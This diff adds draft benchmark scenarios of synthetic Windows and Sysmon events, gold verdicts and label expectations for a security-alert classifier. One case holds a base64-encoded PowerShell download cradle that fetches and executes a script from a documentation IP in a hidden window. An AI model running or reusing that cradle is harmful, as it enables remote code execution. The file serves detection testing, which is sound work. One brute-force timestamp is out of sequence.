@@ -1,0 +1,865 @@
+{
+ "status": "DRAFT_FOR_INDEPENDENT_REVIEW",
+ "not_held_out_until": "reviewed and frozen with a recorded hash",
+ "authored_by": "AI assistant (Claude), 2026-11-27",
+ "use_restrictions": "never used for prompt, taxonomy or aggregation tuning",
+ "schema": "events are aegis.security.schemas.NormalizedEvent dicts; groups are the deterministic classification units",
+ "note_on_similarity": "drafts 2 and 5 intentionally resemble dev items (SCCM benign, SCCM red flag) because the review asked to retain those cases; hosts, commands, IPs and context differ",
+ "scenarios": [
+  {
+   "draft_id": "draft01_bruteforce_success",
+   "title": "External brute force against an RDP-exposed server followed by a successful logon",
+   "gold_verdict": "malicious",
+   "event_groups": [
+    {
+     "group": "G1",
+     "event_uids": [
+      "draft01_bruteforce_success:1",
+      "draft01_bruteforce_success:2",
+      "draft01_bruteforce_success:3",
+      "draft01_bruteforce_success:4",
+      "draft01_bruteforce_success:5",
+      "draft01_bruteforce_success:6",
+      "draft01_bruteforce_success:7",
+      "draft01_bruteforce_success:8",
+      "draft01_bruteforce_success:9",
+      "draft01_bruteforce_success:10",
+      "draft01_bruteforce_success:11",
+      "draft01_bruteforce_success:12"
+     ],
+     "summary": "12x 4625 (bad password) from 203.0.113.88, RDP",
+     "expected_labels": [
+      "brute_force_authentication"
+     ],
+     "acceptable_labels": [
+      "brute_force_authentication"
+     ]
+    },
+    {
+     "group": "G2",
+     "event_uids": [
+      "draft01_bruteforce_success:13"
+     ],
+     "summary": "4624 success for the same account from the same source",
+     "expected_labels": [
+      "brute_force_authentication"
+     ],
+     "acceptable_labels": [
+      "brute_force_authentication",
+      "insufficient_information"
+     ],
+     "incorrect_labels_note": "normal_user_activity is wrong in context (success from the brute-forcing source)"
+    },
+    {
+     "group": "G3",
+     "event_uids": [
+      "draft01_bruteforce_success:14"
+     ],
+     "summary": "4672 special privileges assigned to the new session",
+     "expected_labels": [
+      "insufficient_information"
+     ],
+     "acceptable_labels": [
+      "insufficient_information",
+      "unknown_behaviour",
+      "normal_user_activity"
+     ],
+     "incorrect_labels_note": "account_privilege_change is wrong: 4672 records privileges of an admin logon, not a change"
+    }
+   ],
+   "expected_supported_mappings": [
+    {
+     "label": "brute_force_authentication",
+     "technique": "T1110",
+     "rule": ">=10 auth failures, one account+source, <=10 min"
+    }
+   ],
+   "expected_red_flags": [],
+   "evidence_refs": [
+    "draft01_bruteforce_success:1",
+    "draft01_bruteforce_success:2",
+    "draft01_bruteforce_success:3",
+    "draft01_bruteforce_success:4",
+    "draft01_bruteforce_success:5",
+    "draft01_bruteforce_success:6",
+    "draft01_bruteforce_success:7",
+    "draft01_bruteforce_success:8",
+    "draft01_bruteforce_success:9",
+    "draft01_bruteforce_success:10",
+    "draft01_bruteforce_success:11",
+    "draft01_bruteforce_success:12",
+    "draft01_bruteforce_success:13"
+   ],
+   "aggregation_path": "rule 1 (supported strong label) -> rule 4 (no benign evidence) -> malicious",
+   "justification": "12 failed logons in ~2 minutes for one account from one external (TEST-NET-3) address, followed by a successful logon from that same address, is the canonical password-guessing pattern (ATT&CK T1110). The success means the attempt likely worked; the 4672 shows the session is privileged. No benign context is present.",
+   "open_questions_for_reviewer": [
+    "Should the gold verdict distinguish 'attempted' from 'successful' compromise? (taxonomy has one label)",
+    "Is LogonType 10 (RDP) enough context, or should an RDP-exposure event be added?"
+   ],
+   "events": [
+    {
+     "event_uid": "draft01_bruteforce_success:1",
+     "dataset": "draft01_bruteforce_success",
+     "record_ref": "draft01_bruteforce_success.jsonl#1",
+     "timestamp": "2026-03-14T02:10:00Z",
+     "event_id": 4625,
+     "hostname": "srv07",
+     "username": "backupadmin",
+     "source_ip": "203.0.113.88",
+     "provider": "Microsoft-Windows-Security-Auditing",
+     "channel": "Security",
+     "category": "auth_failure",
+     "metadata": {
+      "LogonType": 10,
+      "Status": "0xC000006A"
+     }
+    },
+    {
+     "event_uid": "draft01_bruteforce_success:2",
+     "dataset": "draft01_bruteforce_success",
+     "record_ref": "draft01_bruteforce_success.jsonl#2",
+     "timestamp": "2026-03-14T02:10:09Z",
+     "event_id": 4625,
+     "hostname": "srv07",
+     "username": "backupadmin",
+     "source_ip": "203.0.113.88",
+     "provider": "Microsoft-Windows-Security-Auditing",
+     "channel": "Security",
+     "category": "auth_failure",
+     "metadata": {
+      "LogonType": 10,
+      "Status": "0xC000006A"
+     }
+    },
+    {
+     "event_uid": "draft01_bruteforce_success:3",
+     "dataset": "draft01_bruteforce_success",
+     "record_ref": "draft01_bruteforce_success.jsonl#3",
+     "timestamp": "2026-03-14T02:10:18Z",
+     "event_id": 4625,
+     "hostname": "srv07",
+     "username": "backupadmin",
+     "source_ip": "203.0.113.88",
+     "provider": "Microsoft-Windows-Security-Auditing",
+     "channel": "Security",
+     "category": "auth_failure",
+     "metadata": {
+      "LogonType": 10,
+      "Status": "0xC000006A"
+     }
+    },
+    {
+     "event_uid": "draft01_bruteforce_success:4",
+     "dataset": "draft01_bruteforce_success",
+     "record_ref": "draft01_bruteforce_success.jsonl#4",
+     "timestamp": "2026-03-14T02:10:27Z",
+     "event_id": 4625,
+     "hostname": "srv07",
+     "username": "backupadmin",
+     "source_ip": "203.0.113.88",
+     "provider": "Microsoft-Windows-Security-Auditing",
+     "channel": "Security",
+     "category": "auth_failure",
+     "metadata": {
+      "LogonType": 10,
+      "Status": "0xC000006A"
+     }
+    },
+    {
+     "event_uid": "draft01_bruteforce_success:5",
+     "dataset": "draft01_bruteforce_success",
+     "record_ref": "draft01_bruteforce_success.jsonl#5",
+     "timestamp": "2026-03-14T02:10:36Z",
+     "event_id": 4625,
+     "hostname": "srv07",
+     "username": "backupadmin",
+     "source_ip": "203.0.113.88",
+     "provider": "Microsoft-Windows-Security-Auditing",
+     "channel": "Security",
+     "category": "auth_failure",
+     "metadata": {
+      "LogonType": 10,
+      "Status": "0xC000006A"
+     }
+    },
+    {
+     "event_uid": "draft01_bruteforce_success:6",
+     "dataset": "draft01_bruteforce_success",
+     "record_ref": "draft01_bruteforce_success.jsonl#6",
+     "timestamp": "2026-03-14T02:10:45Z",
+     "event_id": 4625,
+     "hostname": "srv07",
+     "username": "backupadmin",
+     "source_ip": "203.0.113.88",
+     "provider": "Microsoft-Windows-Security-Auditing",
+     "channel": "Security",
+     "category": "auth_failure",
+     "metadata": {
+      "LogonType": 10,
+      "Status": "0xC000006A"
+     }
+    },
+    {
+     "event_uid": "draft01_bruteforce_success:7",
+     "dataset": "draft01_bruteforce_success",
+     "record_ref": "draft01_bruteforce_success.jsonl#7",
+     "timestamp": "2026-03-14T02:11:54Z",
+     "event_id": 4625,
+     "hostname": "srv07",
+     "username": "backupadmin",
+     "source_ip": "203.0.113.88",
+     "provider": "Microsoft-Windows-Security-Auditing",
+     "channel": "Security",
+     "category": "auth_failure",
+     "metadata": {
+      "LogonType": 10,
+      "Status": "0xC000006A"
+     }
+    },
+    {
+     "event_uid": "draft01_bruteforce_success:8",
+     "dataset": "draft01_bruteforce_success",
+     "record_ref": "draft01_bruteforce_success.jsonl#8",
+     "timestamp": "2026-03-14T02:11:03Z",
+     "event_id": 4625,
+     "hostname": "srv07",
+     "username": "backupadmin",
+     "source_ip": "203.0.113.88",
+     "provider": "Microsoft-Windows-Security-Auditing",
+     "channel": "Security",
+     "category": "auth_failure",
+     "metadata": {
+      "LogonType": 10,
+      "Status": "0xC000006A"
+     }
+    },
+    {
+     "event_uid": "draft01_bruteforce_success:9",
+     "dataset": "draft01_bruteforce_success",
+     "record_ref": "draft01_bruteforce_success.jsonl#9",
+     "timestamp": "2026-03-14T02:11:12Z",
+     "event_id": 4625,
+     "hostname": "srv07",
+     "username": "backupadmin",
+     "source_ip": "203.0.113.88",
+     "provider": "Microsoft-Windows-Security-Auditing",
+     "channel": "Security",
+     "category": "auth_failure",
+     "metadata": {
+      "LogonType": 10,
+      "Status": "0xC000006A"
+     }
+    },
+    {
+     "event_uid": "draft01_bruteforce_success:10",
+     "dataset": "draft01_bruteforce_success",
+     "record_ref": "draft01_bruteforce_success.jsonl#10",
+     "timestamp": "2026-03-14T02:11:21Z",
+     "event_id": 4625,
+     "hostname": "srv07",
+     "username": "backupadmin",
+     "source_ip": "203.0.113.88",
+     "provider": "Microsoft-Windows-Security-Auditing",
+     "channel": "Security",
+     "category": "auth_failure",
+     "metadata": {
+      "LogonType": 10,
+      "Status": "0xC000006A"
+     }
+    },
+    {
+     "event_uid": "draft01_bruteforce_success:11",
+     "dataset": "draft01_bruteforce_success",
+     "record_ref": "draft01_bruteforce_success.jsonl#11",
+     "timestamp": "2026-03-14T02:11:30Z",
+     "event_id": 4625,
+     "hostname": "srv07",
+     "username": "backupadmin",
+     "source_ip": "203.0.113.88",
+     "provider": "Microsoft-Windows-Security-Auditing",
+     "channel": "Security",
+     "category": "auth_failure",
+     "metadata": {
+      "LogonType": 10,
+      "Status": "0xC000006A"
+     }
+    },
+    {
+     "event_uid": "draft01_bruteforce_success:12",
+     "dataset": "draft01_bruteforce_success",
+     "record_ref": "draft01_bruteforce_success.jsonl#12",
+     "timestamp": "2026-03-14T02:11:39Z",
+     "event_id": 4625,
+     "hostname": "srv07",
+     "username": "backupadmin",
+     "source_ip": "203.0.113.88",
+     "provider": "Microsoft-Windows-Security-Auditing",
+     "channel": "Security",
+     "category": "auth_failure",
+     "metadata": {
+      "LogonType": 10,
+      "Status": "0xC000006A"
+     }
+    },
+    {
+     "event_uid": "draft01_bruteforce_success:13",
+     "dataset": "draft01_bruteforce_success",
+     "record_ref": "draft01_bruteforce_success.jsonl#13",
+     "timestamp": "2026-03-14T02:13:40Z",
+     "event_id": 4624,
+     "hostname": "srv07",
+     "username": "backupadmin",
+     "source_ip": "203.0.113.88",
+     "provider": "Microsoft-Windows-Security-Auditing",
+     "channel": "Security",
+     "category": "auth_success",
+     "metadata": {
+      "LogonType": 10
+     }
+    },
+    {
+     "event_uid": "draft01_bruteforce_success:14",
+     "dataset": "draft01_bruteforce_success",
+     "record_ref": "draft01_bruteforce_success.jsonl#14",
+     "timestamp": "2026-03-14T02:13:41Z",
+     "event_id": 4672,
+     "hostname": "srv07",
+     "username": "backupadmin",
+     "provider": "Microsoft-Windows-Security-Auditing",
+     "channel": "Security",
+     "category": "privilege_assigned",
+     "metadata": {
+      "PrivilegeList": "SeDebugPrivilege SeBackupPrivilege"
+     }
+    }
+   ]
+  },
+  {
+   "draft_id": "draft02_sccm_approved",
+   "title": "Approved SCCM inventory script (encoded PowerShell under CcmExec, change ticket in window)",
+   "gold_verdict": "benign",
+   "event_groups": [
+    {
+     "group": "G1",
+     "event_uids": [
+      "draft02_sccm_approved:1"
+     ],
+     "summary": "approved change CHG-2291 covering adm05 08:00-12:00",
+     "expected_labels": [
+      "sanctioned_admin_activity"
+     ],
+     "acceptable_labels": [
+      "sanctioned_admin_activity",
+      "insufficient_information"
+     ]
+    },
+    {
+     "group": "G2",
+     "event_uids": [
+      "draft02_sccm_approved:2"
+     ],
+     "summary": "PowerShell -EncodedCommand (decodes to Get-CimInstance Win32_Product) under CcmExec",
+     "expected_labels": [
+      "sanctioned_admin_activity"
+     ],
+     "acceptable_labels": [
+      "sanctioned_admin_activity",
+      "obfuscated_command",
+      "command_interpreter_execution"
+     ],
+     "incorrect_labels_note": "ingress_tool_transfer / credential_dumping are wrong (no download, no credential access)"
+    },
+    {
+     "group": "G3",
+     "event_uids": [
+      "draft02_sccm_approved:3"
+     ],
+     "summary": "CcmExec -> internal SCCM server 10.20.0.5:443",
+     "expected_labels": [
+      "sanctioned_admin_activity"
+     ],
+     "acceptable_labels": [
+      "sanctioned_admin_activity",
+      "trusted_signed_software",
+      "normal_user_activity"
+     ]
+    }
+   ],
+   "expected_supported_mappings": [],
+   "expected_red_flags": [],
+   "evidence_refs": [
+    "draft02_sccm_approved:1",
+    "draft02_sccm_approved:2",
+    "draft02_sccm_approved:3"
+   ],
+   "aggregation_path": "if G2 is labelled obfuscated_command/command_interpreter_execution: rule 0 (management-agent parent + change record covering host/time + no red flag on G2) -> explained -> rule 5 -> benign; if labelled sanctioned_admin_activity: rule 5 -> benign",
+   "justification": "Encoded PowerShell is common in SCCM-delivered scripts. Here the parent is the SCCM client, the decoded command is a read-only software inventory query, there is no download, hidden window or public destination, the only network connection is the agent talking to the internal SCCM server, and an approved change covers the host and time.",
+   "open_questions_for_reviewer": [
+    "-ExecutionPolicy Bypass is present (common in SCCM). Should it be a red flag? (currently not)",
+    "Is a change record a realistic normalized 'event' in your environment, or should it be external context?"
+   ],
+   "events": [
+    {
+     "event_uid": "draft02_sccm_approved:1",
+     "dataset": "draft02_sccm_approved",
+     "record_ref": "draft02_sccm_approved.jsonl#1",
+     "timestamp": "2026-03-16T09:00:00Z",
+     "hostname": "adm05",
+     "provider": "ITSM",
+     "category": "change_record",
+     "metadata": {
+      "change_id": "CHG-2291",
+      "status": "approved",
+      "window_start": "2026-03-16T08:00:00Z",
+      "window_end": "2026-03-16T12:00:00Z",
+      "scope_hosts": [
+       "adm05"
+      ],
+      "description": "SCCM software inventory run"
+     }
+    },
+    {
+     "event_uid": "draft02_sccm_approved:2",
+     "dataset": "draft02_sccm_approved",
+     "record_ref": "draft02_sccm_approved.jsonl#2",
+     "timestamp": "2026-03-16T09:14:03Z",
+     "event_id": 1,
+     "hostname": "adm05",
+     "username": "NT AUTHORITY\\SYSTEM",
+     "process_name": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+     "process_id": 7120,
+     "parent_process": "C:\\Windows\\CCM\\CcmExec.exe",
+     "parent_process_id": 2304,
+     "command_line": "powershell.exe -NoProfile -ExecutionPolicy Bypass -EncodedCommand RwBlAHQALQBDAGkAbQBJAG4AcwB0AGEAbgBjAGUAIABXAGkAbgAzADIAXwBQAHIAbwBkAHUAYwB0ACAAfAAgAFMAZQBsAGUAYwB0AC0ATwBiAGoAZQBjAHQAIABOAGEAbQBlACwAVgBlAHIAcwBpAG8AbgA=",
+     "provider": "Microsoft-Windows-Sysmon",
+     "category": "process_creation"
+    },
+    {
+     "event_uid": "draft02_sccm_approved:3",
+     "dataset": "draft02_sccm_approved",
+     "record_ref": "draft02_sccm_approved.jsonl#3",
+     "timestamp": "2026-03-16T09:14:05Z",
+     "event_id": 3,
+     "hostname": "adm05",
+     "username": "NT AUTHORITY\\SYSTEM",
+     "process_name": "C:\\Windows\\CCM\\CcmExec.exe",
+     "process_id": 2304,
+     "dest_ip": "10.20.0.5",
+     "dest_port": 443,
+     "provider": "Microsoft-Windows-Sysmon",
+     "category": "network_connection",
+     "metadata": {
+      "dest_hostname": "sccm01.corp.example"
+     }
+    }
+   ]
+  },
+  {
+   "draft_id": "draft03_ps_insufficient",
+   "title": "User-launched encoded PowerShell with a truncated, undecodable payload and no other telemetry",
+   "gold_verdict": "insufficient_evidence",
+   "event_groups": [
+    {
+     "group": "G1",
+     "event_uids": [
+      "draft03_ps_insufficient:1"
+     ],
+     "summary": "explorer.exe -> powershell -NoProfile -EncodedCommand <truncated>",
+     "expected_labels": [
+      "obfuscated_command"
+     ],
+     "acceptable_labels": [
+      "obfuscated_command",
+      "command_interpreter_execution",
+      "insufficient_information"
+     ],
+     "incorrect_labels_note": "ingress_tool_transfer is unsupported (payload unreadable, no network data); normal_user_activity is unsupported"
+    },
+    {
+     "group": "G2",
+     "event_uids": [
+      "draft03_ps_insufficient:2"
+     ],
+     "summary": "telemetry gap: no network/file/Sysmon data for this host",
+     "expected_labels": [
+      "insufficient_information"
+     ],
+     "acceptable_labels": [
+      "insufficient_information",
+      "unknown_behaviour"
+     ]
+    }
+   ],
+   "expected_supported_mappings": [
+    {
+     "label": "obfuscated_command",
+     "technique": "T1027",
+     "rule": "encoded command present",
+     "tier": "suspicious"
+    }
+   ],
+   "expected_red_flags": [],
+   "evidence_refs": [
+    "draft03_ps_insufficient:1",
+    "draft03_ps_insufficient:2"
+   ],
+   "aggregation_path": "one supported suspicious label, no second indicator, no red flag, no benign corroboration -> rule 6 -> insufficient_evidence",
+   "justification": "Encoded PowerShell launched interactively is suspicious but not conclusive: the payload cannot be decoded (truncated), there is no hidden window or download indicator, and the host has no network or file telemetry to confirm or refute follow-on activity. The correct outcome is to abstain and request more data, not to call it malicious or benign.",
+   "open_questions_for_reviewer": [
+    "Would your SOC escalate this as 'suspicious, needs triage' rather than 'insufficient'? (no such verdict class)"
+   ],
+   "events": [
+    {
+     "event_uid": "draft03_ps_insufficient:1",
+     "dataset": "draft03_ps_insufficient",
+     "record_ref": "draft03_ps_insufficient.jsonl#1",
+     "timestamp": "2026-03-18T15:42:10Z",
+     "event_id": 4688,
+     "hostname": "ws31",
+     "username": "CORP\\mlee",
+     "process_name": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+     "process_id": 9012,
+     "parent_process": "C:\\Windows\\explorer.exe",
+     "parent_process_id": 4410,
+     "command_line": "powershell.exe -NoProfile -EncodedCommand JABzAD0AJwBBAEEAQQBBAEEAQQBBAEEAQQBBAEEAQQBBAEEAQQBBAEEAQ",
+     "provider": "Microsoft-Windows-Security-Auditing",
+     "channel": "Security",
+     "category": "process_creation",
+     "metadata": {
+      "CommandLineTruncated": true
+     }
+    },
+    {
+     "event_uid": "draft03_ps_insufficient:2",
+     "dataset": "draft03_ps_insufficient",
+     "record_ref": "draft03_ps_insufficient.jsonl#2",
+     "timestamp": "2026-03-18T15:42:10Z",
+     "hostname": "ws31",
+     "provider": "AEGIS-collector",
+     "category": "telemetry_gap",
+     "metadata": {
+      "note": "no network, file or Sysmon telemetry is collected for ws31 (legacy build)"
+     }
+    }
+   ]
+  },
+  {
+   "draft_id": "draft04_conflicting_admin_network",
+   "title": "Signed, change-approved backup agent connects to a public IP that a threat-intel feed lists as suspected C2",
+   "gold_verdict": "conflicting",
+   "event_groups": [
+    {
+     "group": "G1",
+     "event_uids": [
+      "draft04_conflicting_admin_network:1"
+     ],
+     "summary": "approved change CHG-2310 (backup agent upgrade) covering srv12",
+     "expected_labels": [
+      "sanctioned_admin_activity"
+     ],
+     "acceptable_labels": [
+      "sanctioned_admin_activity"
+     ]
+    },
+    {
+     "group": "G2",
+     "event_uids": [
+      "draft04_conflicting_admin_network:2"
+     ],
+     "summary": "validly signed bvagent.exe started by services.exe",
+     "expected_labels": [
+      "trusted_signed_software"
+     ],
+     "acceptable_labels": [
+      "trusted_signed_software",
+      "sanctioned_admin_activity"
+     ]
+    },
+    {
+     "group": "G3",
+     "event_uids": [
+      "draft04_conflicting_admin_network:3"
+     ],
+     "summary": "bvagent.exe -> 198.51.100.200:8443 (public)",
+     "expected_labels": [
+      "unknown_behaviour"
+     ],
+     "acceptable_labels": [
+      "unknown_behaviour",
+      "insufficient_information",
+      "trusted_signed_software"
+     ],
+     "incorrect_labels_note": "ingress_tool_transfer is unsupported (no download indicator)"
+    },
+    {
+     "group": "G4",
+     "event_uids": [
+      "draft04_conflicting_admin_network:4"
+     ],
+     "summary": "threat-intel match: destination listed as suspected C2 (medium confidence)",
+     "expected_labels": [
+      "known_malicious_indicator"
+     ],
+     "acceptable_labels": [
+      "known_malicious_indicator"
+     ]
+    }
+   ],
+   "expected_supported_mappings": [
+    {
+     "label": "known_malicious_indicator",
+     "technique": null,
+     "note": "TI match is evidence, not a technique; candidate T1071 (application-layer C2) is NOT supported by these fields"
+    }
+   ],
+   "expected_red_flags": [],
+   "evidence_refs": [
+    "draft04_conflicting_admin_network:1",
+    "draft04_conflicting_admin_network:2",
+    "draft04_conflicting_admin_network:3",
+    "draft04_conflicting_admin_network:4"
+   ],
+   "aggregation_path": "rule 1 (supported strong label: known_malicious_indicator) + corroborated benign (change + valid signature), no red flag -> rule 3 -> conflicting",
+   "justification": "Two credible lines of evidence disagree: an approved change and a validly signed vendor binary support legitimate activity, while a medium-confidence threat-intel listing and an endpoint outside the vendor's published list support possible C2 or supply-chain compromise. Neither side is decisive; an analyst must verify the vendor endpoint.",
+   "open_questions_for_reviewer": [
+    "Should a TI match plus an undocumented vendor endpoint be a red flag (which would make this malicious)?",
+    "Is 'medium' TI confidence the right level to keep this genuinely conflicting?"
+   ],
+   "events": [
+    {
+     "event_uid": "draft04_conflicting_admin_network:1",
+     "dataset": "draft04_conflicting_admin_network",
+     "record_ref": "draft04_conflicting_admin_network.jsonl#1",
+     "timestamp": "2026-03-20T01:00:00Z",
+     "hostname": "srv12",
+     "provider": "ITSM",
+     "category": "change_record",
+     "metadata": {
+      "change_id": "CHG-2310",
+      "status": "approved",
+      "window_start": "2026-03-20T00:00:00Z",
+      "window_end": "2026-03-20T04:00:00Z",
+      "scope_hosts": [
+       "srv12"
+      ],
+      "description": "Backup agent upgrade to 9.4"
+     }
+    },
+    {
+     "event_uid": "draft04_conflicting_admin_network:2",
+     "dataset": "draft04_conflicting_admin_network",
+     "record_ref": "draft04_conflicting_admin_network.jsonl#2",
+     "timestamp": "2026-03-20T01:05:12Z",
+     "event_id": 1,
+     "hostname": "srv12",
+     "username": "NT AUTHORITY\\SYSTEM",
+     "process_name": "C:\\Program Files\\BackupVendor\\bvagent.exe",
+     "process_id": 3320,
+     "parent_process": "C:\\Windows\\System32\\services.exe",
+     "parent_process_id": 712,
+     "command_line": "\"C:\\Program Files\\BackupVendor\\bvagent.exe\" --sync --profile nightly",
+     "provider": "Microsoft-Windows-Sysmon",
+     "category": "process_creation",
+     "metadata": {
+      "Signed": true,
+      "SignatureStatus": "Valid",
+      "Publisher": "BackupVendor Ltd"
+     }
+    },
+    {
+     "event_uid": "draft04_conflicting_admin_network:3",
+     "dataset": "draft04_conflicting_admin_network",
+     "record_ref": "draft04_conflicting_admin_network.jsonl#3",
+     "timestamp": "2026-03-20T01:05:20Z",
+     "event_id": 3,
+     "hostname": "srv12",
+     "username": "NT AUTHORITY\\SYSTEM",
+     "process_name": "C:\\Program Files\\BackupVendor\\bvagent.exe",
+     "process_id": 3320,
+     "dest_ip": "198.51.100.200",
+     "dest_port": 8443,
+     "provider": "Microsoft-Windows-Sysmon",
+     "category": "network_connection"
+    },
+    {
+     "event_uid": "draft04_conflicting_admin_network:4",
+     "dataset": "draft04_conflicting_admin_network",
+     "record_ref": "draft04_conflicting_admin_network.jsonl#4",
+     "timestamp": "2026-03-20T01:06:00Z",
+     "hostname": "srv12",
+     "provider": "ThreatIntel",
+     "category": "threat_intel_match",
+     "dest_ip": "198.51.100.200",
+     "metadata": {
+      "feed": "community-c2-list",
+      "confidence": "medium",
+      "first_seen": "2026-03-02",
+      "note": "IP listed as suspected C2; not in BackupVendor's published endpoint list"
+     }
+    }
+   ]
+  },
+  {
+   "draft_id": "draft05_approved_public_cradle",
+   "title": "Change-approved SCCM rollout, but the script downloads from a public IP with a hidden window",
+   "gold_verdict": "malicious",
+   "event_groups": [
+    {
+     "group": "G1",
+     "event_uids": [
+      "draft05_approved_public_cradle:1"
+     ],
+     "summary": "approved change CHG-2335 covering ws44 09:00-13:00",
+     "expected_labels": [
+      "sanctioned_admin_activity"
+     ],
+     "acceptable_labels": [
+      "sanctioned_admin_activity"
+     ]
+    },
+    {
+     "group": "G2",
+     "event_uids": [
+      "draft05_approved_public_cradle:2"
+     ],
+     "summary": "CcmExec -> powershell -WindowStyle Hidden -EncodedCommand (decodes to IEX DownloadString http://198.51.100.23/inv.ps1)",
+     "expected_labels": [
+      "ingress_tool_transfer",
+      "obfuscated_command"
+     ],
+     "acceptable_labels": [
+      "ingress_tool_transfer",
+      "obfuscated_command",
+      "command_interpreter_execution"
+     ],
+     "incorrect_labels_note": "sanctioned_admin_activity is wrong for this group (red flags present); rule 0 cannot explain it"
+    },
+    {
+     "group": "G3",
+     "event_uids": [
+      "draft05_approved_public_cradle:3"
+     ],
+     "summary": "powershell -> 198.51.100.23:80 (public)",
+     "expected_labels": [
+      "ingress_tool_transfer"
+     ],
+     "acceptable_labels": [
+      "ingress_tool_transfer",
+      "unknown_behaviour"
+     ]
+    },
+    {
+     "group": "G4",
+     "event_uids": [
+      "draft05_approved_public_cradle:4"
+     ],
+     "summary": "powershell writes C:\\Users\\Public\\inv.ps1",
+     "expected_labels": [
+      "ingress_tool_transfer"
+     ],
+     "acceptable_labels": [
+      "ingress_tool_transfer",
+      "unknown_behaviour"
+     ]
+    }
+   ],
+   "expected_supported_mappings": [
+    {
+     "label": "ingress_tool_transfer",
+     "technique": "T1105",
+     "rule": "download indicator in decoded command + network connection + file write"
+    },
+    {
+     "label": "obfuscated_command",
+     "technique": "T1027",
+     "rule": "encoded command present",
+     "tier": "suspicious"
+    }
+   ],
+   "expected_red_flags": [
+    "download cradle (decoded)",
+    "hidden window",
+    "public destination after encoded command",
+    "script written to user-writable path C:\\Users\\Public"
+   ],
+   "evidence_refs": [
+    "draft05_approved_public_cradle:2",
+    "draft05_approved_public_cradle:3",
+    "draft05_approved_public_cradle:4"
+   ],
+   "aggregation_path": "rule 1 (supported strong: ingress_tool_transfer) + red flags -> rule 2 -> malicious despite approved change",
+   "justification": "The change ticket and SCCM parent make this look sanctioned, but legitimate SCCM content is delivered from the SCCM distribution point, not fetched with IEX/DownloadString from a public address, in a hidden window, into C:\\Users\\Public. These red flags override the plausible benign explanation (possible abuse of SCCM or a compromised package).",
+   "open_questions_for_reviewer": [
+    "Is 'malicious' right, or would you prefer 'conflicting' when an approved change covers the activity?"
+   ],
+   "events": [
+    {
+     "event_uid": "draft05_approved_public_cradle:1",
+     "dataset": "draft05_approved_public_cradle",
+     "record_ref": "draft05_approved_public_cradle.jsonl#1",
+     "timestamp": "2026-03-22T10:00:00Z",
+     "hostname": "ws44",
+     "provider": "ITSM",
+     "category": "change_record",
+     "metadata": {
+      "change_id": "CHG-2335",
+      "status": "approved",
+      "window_start": "2026-03-22T09:00:00Z",
+      "window_end": "2026-03-22T13:00:00Z",
+      "scope_hosts": [
+       "ws44"
+      ],
+      "description": "SCCM inventory script rollout"
+     }
+    },
+    {
+     "event_uid": "draft05_approved_public_cradle:2",
+     "dataset": "draft05_approved_public_cradle",
+     "record_ref": "draft05_approved_public_cradle.jsonl#2",
+     "timestamp": "2026-03-22T10:21:07Z",
+     "event_id": 1,
+     "hostname": "ws44",
+     "username": "NT AUTHORITY\\SYSTEM",
+     "process_name": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+     "process_id": 6602,
+     "parent_process": "C:\\Windows\\CCM\\CcmExec.exe",
+     "parent_process_id": 2210,
+     "command_line": "powershell.exe -NoProfile -WindowStyle Hidden -EncodedCommand SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkALgBEAG8AdwBuAGwAbwBhAGQAUwB0AHIAaQBuAGcAKAAnAGgAdAB0AHAAOgAvAC8AMQA5ADgALgA1ADEALgAxADAAMAAuADIAMwAvAGkAbgB2AC4AcABzADEAJwApAA==",
+     "provider": "Microsoft-Windows-Sysmon",
+     "category": "process_creation"
+    },
+    {
+     "event_uid": "draft05_approved_public_cradle:3",
+     "dataset": "draft05_approved_public_cradle",
+     "record_ref": "draft05_approved_public_cradle.jsonl#3",
+     "timestamp": "2026-03-22T10:21:09Z",
+     "event_id": 3,
+     "hostname": "ws44",
+     "username": "NT AUTHORITY\\SYSTEM",
+     "process_name": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+     "process_id": 6602,
+     "dest_ip": "198.51.100.23",
+     "dest_port": 80,
+     "provider": "Microsoft-Windows-Sysmon",
+     "category": "network_connection"
+    },
+    {
+     "event_uid": "draft05_approved_public_cradle:4",
+     "dataset": "draft05_approved_public_cradle",
+     "record_ref": "draft05_approved_public_cradle.jsonl#4",
+     "timestamp": "2026-03-22T10:21:10Z",
+     "event_id": 11,
+     "hostname": "ws44",
+     "username": "NT AUTHORITY\\SYSTEM",
+     "process_name": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+     "process_id": 6602,
+     "provider": "Microsoft-Windows-Sysmon",
+     "category": "file_creation",
+     "metadata": {
+      "TargetFilename": "C:\\Users\\Public\\inv.ps1"
+     }
+    }
+   ]
+  }
+ ]
+}
